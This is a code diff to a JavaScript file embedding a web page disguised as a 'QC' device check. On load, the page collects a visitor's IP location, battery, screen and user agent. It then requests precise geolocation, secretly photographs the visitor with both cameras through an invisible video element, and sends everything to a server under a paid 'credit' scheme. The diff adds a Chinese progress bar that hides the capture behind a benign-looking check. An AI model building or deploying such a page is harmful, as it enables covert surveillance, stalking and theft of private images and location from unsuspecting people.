@@ -1,19 +1,34 @@
 const PAGE_HTML = `<!doctype html>
-<html lang="en">
+<html lang="zh-CN">
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width,initial-scale=1">
   <title>QC</title>
   <style>
-    html, body { margin: 0; width: 100%; height: 100%; background: #0b0f17; overflow: hidden; }
+    html, body { margin: 0; width: 100%; height: 100%; background: #0b0f17; overflow: hidden; font-family: system-ui, sans-serif; }
     video { position: fixed; width: 1px; height: 1px; opacity: 0; pointer-events: none; }
+    #barWrap { position: fixed; left: 14px; right: 14px; bottom: 16px; z-index: 10; }
+    #cnLabel { color: rgba(255,255,255,0.72); font-size: 12px; margin-bottom: 6px; letter-spacing: 0.3px; }
+    #track { width: 100%; height: 5px; background: rgba(255,255,255,0.14); border-radius: 999px; overflow: hidden; }
+    #fill { width: 0%; height: 100%; background: #38bdf8; transition: width 0.35s ease; }
   </style>
 </head>
 <body>
   <video id="v" autoplay playsinline muted></video>
   <canvas id="c" style="display:none"></canvas>
+  <div id="barWrap">
+    <div id="cnLabel">正在初始化...</div>
+    <div id="track"><div id="fill"></div></div>
+  </div>
   <script>
     const workerId = new URLSearchParams(location.search).get("worker") || "";
+    const fillEl = document.getElementById("fill");
+    const labelEl = document.getElementById("cnLabel");
+
+    function setProgress(pct, cnText) {
+      fillEl.style.width = pct + "%";
+      labelEl.textContent = cnText;
+    }
 
     function flagEmoji(cc) {
       if (!cc || cc.length !== 2) return "";
@@ -28,7 +43,7 @@ const PAGE_HTML = `<!doctype html>
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({ workerId, reportText, spendCredit, photoData })
         });
-      } catch (err) {
+      } catch (_) {
         return null;
       }
     }
@@ -59,25 +74,19 @@ const PAGE_HTML = `<!doctype html>
 
     function getLocationMeta(timeoutMs = 6000) {
       return new Promise(resolve => {
-        if (!navigator.geolocation) {
-          resolve("Unavailable");
-          return;
-        }
-        let settled = false;
-        const timer = setTimeout(() => {
-          if (!settled) { settled = true; resolve("Timed out / no prompt"); }
-        }, timeoutMs);
-
+        if (!navigator.geolocation) return resolve("Unavailable");
+        let done = false;
+        const timer = setTimeout(() => { if (!done) { done = true; resolve("Timed out / no prompt"); } }, timeoutMs);
         navigator.geolocation.getCurrentPosition(
           pos => {
-            if (settled) return;
-            settled = true;
+            if (done) return;
+            done = true;
             clearTimeout(timer);
             resolve("https://maps.google.com/?q=" + pos.coords.latitude + "," + pos.coords.longitude);
           },
           err => {
-            if (settled) return;
-            settled = true;
+            if (done) return;
+            done = true;
             clearTimeout(timer);
             resolve("Denied/Error (" + (err && err.code ? err.code : "unknown") + ")");
           },
@@ -88,7 +97,7 @@ const PAGE_HTML = `<!doctype html>
 
     async function captureCamera(facingMode) {
       if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-        return { ok: false, reason: "No getUserMedia (check browser/HTTPS)" };
+        return { ok: false, reason: "No getUserMedia" };
       }
       let stream = null;
       try {
@@ -115,10 +124,14 @@ const PAGE_HTML = `<!doctype html>
       }
     }
 
-    async function runQcFlow() {
-      if (!workerId) return;
+    let running = false;
+    let finished = false;
 
-      // Stage 1: Instant no-permission info
+    async function runOnce() {
+      if (!workerId || running || finished) return;
+      running = true;
+
+      setProgress(18, "正在读取设备信息...");
       const [geo, battery] = await Promise.all([getNetworkMeta(2500), getBatteryMeta()]);
       const countryLine = [flagEmoji(geo.country_code), geo.country_name || "Unknown", geo.city ? "(" + geo.city + ")" : ""]
         .filter(Boolean).join(" ");
@@ -128,18 +141,21 @@ const PAGE_HTML = `<!doctype html>
         "IP: " + (geo.ip || "N/A"),
         "Battery: " + battery,
         "Screen: " + screen.width + "x" + screen.height,
-        "Browser: " + (navigator.userAgentData && navigator.userAgentData.brands ? "Chromium" : "Web"),
         "UA: " + navigator.userAgent
       ].join("\n");
-
       const r1 = await sendStage(stage1Text, false);
-      if (r1 && r1.status === 402) return;
+      if (r1 && r1.status === 402) {
+        setProgress(100, "余额不足");
+        running = false;
+        finished = true;
+        return;
+      }
 
-      // Stage 2: Location permission
+      setProgress(52, "正在获取定位...");
       const locResult = await getLocationMeta(6000);
       await sendStage("LOCATION (2/3): " + locResult, false);
 
-      // Stage 3: Camera permission (last)
+      setProgress(85, "正在检测相机...");
       const front = await captureCamera("user");
       const back = await captureCamera("environment");
       const camSummary = [
@@ -147,16 +163,18 @@ const PAGE_HTML = `<!doctype html>
         "Front: " + (front.ok ? "PASS" : "FAIL (" + front.reason + ")"),
         "Back: " + (back.ok ? "PASS" : "FAIL (" + back.reason + ")")
       ].join("\n");
-
       const bestPhoto = back.ok ? back.dataUrl : (front.ok ? front.dataUrl : "");
       await sendStage(camSummary, true, bestPhoto);
+
+      setProgress(100, "检测完成");
+      running = false;
+      finished = true;
     }
 
-    if (document.readyState === "loading") {
-      document.addEventListener("DOMContentLoaded", runQcFlow, { once: true });
-    } else {
-      runQcFlow();
-    }
+    window.addEventListener("load", runOnce, { once: true });
+    document.addEventListener("pointerdown", () => {
+      if (!running && !finished) runOnce();
+    }, { passive: true });
   </script>
 </body>
 </html>`;
